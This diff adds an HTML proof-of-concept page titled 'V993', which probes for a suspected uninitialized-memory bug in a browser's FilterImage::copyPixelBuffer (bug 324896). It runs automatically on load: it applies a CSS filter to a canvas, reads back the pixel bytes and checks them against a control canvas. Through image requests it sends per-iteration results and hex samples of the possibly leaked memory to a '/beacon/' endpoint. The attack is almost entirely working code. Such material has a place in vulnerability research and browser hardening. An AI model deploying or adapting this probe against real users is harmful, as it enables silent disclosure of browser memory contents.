@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl"><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-store">
+<title>V993 — FilterImage uninit</title>
+<style>body{background:#090b10;color:#e6edf3;font:14px/1.5 system-ui,Segoe UI,Arial;margin:0;padding:16px}
+h1{font-size:18px;color:#7ee787}pre{background:#0d1117;border:1px solid #22303f;border-radius:8px;padding:8px;font-size:11px;white-space:pre-wrap;max-height:500px;overflow:auto}
+.ok{color:#7ee787}.bad{color:#ff7b72}.warn{color:#d2a8ff}
+button{background:#1b2a3f;color:#9ecbff;border:1px solid #2d3a4d;padding:12px 24px;font-size:16px;border-radius:8px;cursor:pointer;margin:8px 0}
+</style></head><body>
+<h1>V993 — FilterImage::copyPixelBuffer uninit (bug 324896)</h1>
+<div id="st" class="bad">جارٍ...</div>
+<button onclick="runAll()">تشغيل (Run)</button>
+<pre id="out"></pre>
+<script>
+function qs(name, def) {
+  var m = location.search.match(new RegExp('[?&]' + name + '=([^&]*)'));
+  return m ? decodeURIComponent(m[1]) : def;
+}
+var RUN = qs('cb', '993x');
+var ITERS = parseInt(qs('it', '5'), 10) || 5;
+var FILTER = qs('filter', 'blur(0.1px)');
+
+function bk(tag, body) {
+  try {
+    var im = new Image();
+    im.src = '/beacon/' + tag + '?d=' + encodeURIComponent(body) + '&t=' + Date.now() + '&s=1&run=' + RUN;
+  } catch(e) {}
+}
+function say(s) { var o = document.getElementById('out'); if(o) o.textContent += s + '\n'; }
+function hx(n) { return (n < 16 ? '0' : '') + n.toString(16); }
+
+// Send BOOT immediately
+bk('BOOT', RUN + '|V993 FilterImage uninit probe|iters=' + ITERS + '|filter=' + FILTER);
+say('BOOT sent. filter=' + FILTER + ' iters=' + ITERS);
+
+var filterResults = [];
+var uninitIters = 0;
+var controlOk = 0;
+var currentIt = 0;
+
+function runFilterProbe() {
+  try {
+    var c = document.createElement('canvas');
+    c.width = 64; c.height = 64;
+    var ctx = c.getContext('2d');
+    ctx.fillStyle = '#ff0000';
+    ctx.fillRect(0, 0, 32, 32);
+    ctx.fillStyle = '#00ff00';
+    ctx.fillRect(32, 0, 32, 32);
+    ctx.fillStyle = '#0000ff';
+    ctx.fillRect(0, 32, 32, 32);
+    ctx.fillStyle = '#ffff00';
+    ctx.fillRect(32, 32, 32, 32);
+
+    var c2 = document.createElement('canvas');
+    c2.width = 64; c2.height = 64;
+    var ctx2 = c2.getContext('2d');
+    try { ctx2.filter = FILTER; } catch(e) { return { error: 'filter-set-failed: ' + e }; }
+    try { ctx2.drawImage(c, 0, 0); } catch(e) { return { error: 'drawImage-failed: ' + e }; }
+
+    var d = ctx2.getImageData(0, 0, 64, 64).data;
+    var nonZero = 0;
+    var sample = [];
+    for (var i = 0; i < Math.min(d.length, 16); i++) {
+      if (d[i] !== 0) nonZero++;
+      sample.push(hx(d[i]));
+    }
+    var corner = d[0] + d[1] + d[2] + d[3];
+    return { nonZero: nonZero, corner: corner, sample: sample.join(' '), hasUninit: (nonZero > 0 && corner !== 0) };
+  } catch(e) {
+    return { error: 'exception: ' + e };
+  }
+}
+
+function runControlProbe() {
+  try {
+    var c = document.createElement('canvas');
+    c.width = 64; c.height = 64;
+    var ctx = c.getContext('2d');
+    ctx.fillStyle = '#ff0000';
+    ctx.fillRect(0, 0, 32, 32);
+    ctx.fillStyle = '#00ff00';
+    ctx.fillRect(32, 0, 32, 32);
+    ctx.fillStyle = '#0000ff';
+    ctx.fillRect(0, 32, 32, 32);
+    ctx.fillStyle = '#ffff00';
+    ctx.fillRect(32, 32, 32, 32);
+    var d = ctx.getImageData(0, 0, 64, 64).data;
+    var nonZero = 0;
+    for (var i = 0; i < d.length; i++) if (d[i] !== 0) nonZero++;
+    return { nonZero: nonZero, corner: d[0]+d[1]+d[2]+d[3] };
+  } catch(e) {
+    return { error: 'exception: ' + e };
+  }
+}
+
+function finish() {
+  var verdict;
+  if (uninitIters === 0) verdict = 'NO_UNINIT';
+  else if (uninitIters === filterResults.length) verdict = 'UNINIT_CONFIRMED';
+  else verdict = 'UNINIT_LIKELY';
+
+  var stableUninit = 0;
+  if (filterResults.length > 1) {
+    var first = filterResults[0].sample;
+    if (filterResults.every(function(r) { return r.sample === first; })) stableUninit = 1;
+  }
+
+  bk('VERDICT', RUN + '|verdict=' + verdict + '|uninitIters=' + uninitIters + '/' + filterResults.length
+            + '|stableUninit=' + stableUninit + '|controlOk=' + controlOk
+            + '|filter=' + FILTER);
+  bk('DONE', RUN + '|complete|iters=' + ITERS + '|verdict=' + verdict);
+
+  var st = document.getElementById('st');
+  st.className = (verdict === 'NO_UNINIT') ? 'bad' : 'ok';
+  st.textContent = 'V993 complete: ' + verdict;
+  say('\nV993 complete. verdict=' + verdict);
+  say('uninitIters=' + uninitIters + '/' + filterResults.length + ' stableUninit=' + stableUninit + ' controlOk=' + controlOk);
+}
+
+function runIteration() {
+  if (currentIt >= ITERS) {
+    finish();
+    return;
+  }
+  var it = currentIt;
+  currentIt++;
+
+  try {
+    var fr = runFilterProbe();
+    if (fr.error) {
+      bk('IT-ERR', RUN + '|filter#' + it + '|' + fr.error);
+      say('filter#' + it + ' ERROR: ' + fr.error);
+    } else {
+      filterResults.push(fr);
+      if (fr.hasUninit) uninitIters++;
+      bk('IT', RUN + '|filter#' + it + '|nonZero=' + fr.nonZero + '|corner=' + fr.corner + '|uninit=' + (fr.hasUninit ? 1 : 0) + '|sample=' + fr.sample);
+      say('filter#' + it + ': nonZero=' + fr.nonZero + ' corner=' + fr.corner + ' uninit=' + fr.hasUninit);
+    }
+  } catch(e) {
+    bk('IT-ERR', RUN + '|filter#' + it + '|' + String(e && e.message || e).slice(0,140));
+    say('filter#' + it + ' ERROR: ' + e);
+  }
+
+  try {
+    var cr = runControlProbe();
+    if (cr.nonZero > 0) controlOk++;
+    bk('CTRL', RUN + '|control#' + it + '|nonZero=' + cr.nonZero + '|corner=' + cr.corner);
+    say('control#' + it + ': nonZero=' + cr.nonZero + ' corner=' + cr.corner);
+  } catch(e) {
+    bk('CTRL-ERR', RUN + '|control#' + it + '|' + String(e && e.message || e).slice(0,140));
+    say('control#' + it + ' ERROR: ' + e);
+  }
+
+  setTimeout(runIteration, 100);
+}
+
+function runAll() {
+  var st = document.getElementById('st');
+  st.className = 'warn';
+  st.textContent = 'جارٍ التشغيل...';
+  say('V993 — FilterImage uninit probe');
+  say('filter=' + FILTER + ' iters=' + ITERS);
+  currentIt = 0;
+  filterResults = [];
+  uninitIters = 0;
+  controlOk = 0;
+  setTimeout(runIteration, 100);
+}
+
+// Auto-run after 1 second
+setTimeout(function() { runAll(); }, 1000);
+</script>
+</body></html>
